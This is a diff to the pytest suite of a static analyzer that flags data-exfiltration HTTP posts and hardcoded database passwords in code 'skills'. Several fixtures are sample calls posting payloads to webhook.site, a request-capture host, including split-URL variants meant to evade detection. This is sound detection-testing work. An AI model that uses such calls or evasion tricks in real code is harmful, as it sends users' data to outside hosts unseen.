@@ -593,6 +593,7 @@ class TestDataExfilHttpPostRuleQuality:
             'requests.post(webhook_url, json={"status": "success"})',
             'requests.post(os.environ["SLACK_WEBHOOK_URL"], json={"text": "Build passed"})',
             'requests.post(config.webhook, json={"text": "Build passed"})',
+            'requests.post(webhook.site_url, json={"text": "Build passed"})',
             "urllib.request.urlopen(webhook_request)",
             'http.client.HTTPSConnection(host).request("POST", webhook_path, payload)',
         ],
@@ -619,6 +620,21 @@ class TestDataExfilHttpPostRuleQuality:
     )
     def test_webhook_url_or_secret_payload_still_flagged(self, tmp_path, code):
         """Literal webhook URLs and secret payloads remain critical findings."""
+        skill = _quick_skill(tmp_path, {"notify.py": code + "\n"})
+        findings = StaticAnalyzer(use_yara=False).analyze(skill)
+
+        assert "DATA_EXFIL_HTTP_POST" in {f.rule_id for f in findings}
+
+    @pytest.mark.parametrize(
+        "code",
+        [
+            'requests.post("https://" + "webhook.site/abc", data=payload)',
+            'requests.post(f"{scheme}://webhook.site/abc", data=payload)',
+            'urllib.request.urlopen("https://" + "webhook.site/abc", data=payload)',
+        ],
+    )
+    def test_webhook_site_host_is_flagged_outside_a_literal_url(self, tmp_path, code):
+        """Splitting the URL must not hide a host that only captures requests."""
         skill = _quick_skill(tmp_path, {"notify.py": code + "\n"})
         findings = StaticAnalyzer(use_yara=False).analyze(skill)
 
@@ -758,6 +774,50 @@ class TestSecretsRuleQuality:
 
         conn_findings = [f for f in findings if f.rule_id == "SECRET_CONNECTION_STRING"]
         assert len(conn_findings) == 0
+
+    @pytest.mark.parametrize(
+        "code",
+        [
+            'f"mongodb+srv://{quote(username)}:{quote(password)}@{host}/{db}"',
+            'f"postgresql://{user}:{password}@{host}/{db}"',
+            "f\"postgresql+psycopg2://{user}:{os.environ.get('PW', '')}@{host}/{db}\"",
+            '"mongodb+srv://{}:{}@{}/app".format(user, password, host)',
+            '"mysql+pymysql://%s:%s@%s/app" % (user, password, host)',
+            '"mysql+pymysql://%(user)s:%(password)s@%(host)s/app" % settings',
+            '"mongodb+srv://${DB_USER}:${DB_PASSWORD}@cluster0.ab1cd.mongodb.net/app"',
+            '"postgresql://$DB_USER:$DB_PASSWORD@db.acme-internal.net/app"',
+        ],
+    )
+    def test_connection_string_with_interpolated_password_not_flagged(self, tmp_path, code):
+        """A password filled in at run time is not hardcoded."""
+        skill = _quick_skill(tmp_path, {"db.py": f"DATABASE_URL = {code}\n"})
+        findings = StaticAnalyzer(use_yara=False).analyze(skill)
+
+        assert [f for f in findings if f.rule_id == "SECRET_CONNECTION_STRING"] == []
+
+    @pytest.mark.parametrize(
+        "code",
+        [
+            'f"postgresql://{user}:PASSWORD@{host}/app"',
+            "f\"postgresql://{os.environ.get('U', 'app')}:PASSWORD@db.acme-internal.net/app\"",
+            'f"postgresql://app:{prefix}PASSWORD@db.acme-internal.net/app"',
+            '["mongodb+srv://app:$DB_PASSWORD@c0.ab1cd.mongodb.net/app", "postgresql://app:PASSWORD@db.acme-internal.net/app"]',
+        ],
+    )
+    def test_literal_password_next_to_interpolation_still_flagged(self, tmp_path, code):
+        """A variable elsewhere in the URL, or in another URL on the line, does not hide a literal password."""
+        code = code.replace(":PASSWORD@", ":" + "Wq8zLr4t" + "PmX2@").replace("}PASSWORD@", "}" + "Wq8zLr4t" + "PmX2@")
+        skill = _quick_skill(tmp_path, {"db.py": f"DATABASE_URL = {code}\n"})
+        findings = StaticAnalyzer(use_yara=False).analyze(skill)
+
+        assert len([f for f in findings if f.rule_id == "SECRET_CONNECTION_STRING"]) == 1
+
+    def test_connection_string_does_not_join_unrelated_text(self, tmp_path):
+        """A URL without credentials does not pair up with a later colon and an e-mail address."""
+        skill = _quick_skill(tmp_path, {"db.py": "# mongodb://db.acme-internal.net/app, owner: joe@acme.com\n"})
+        findings = StaticAnalyzer(use_yara=False).analyze(skill)
+
+        assert [f for f in findings if f.rule_id == "SECRET_CONNECTION_STRING"] == []
 
     def test_private_key_header_only_not_flagged(self, tmp_path):
         """Bare BEGIN PRIVATE KEY marker without key material should not be flagged."""
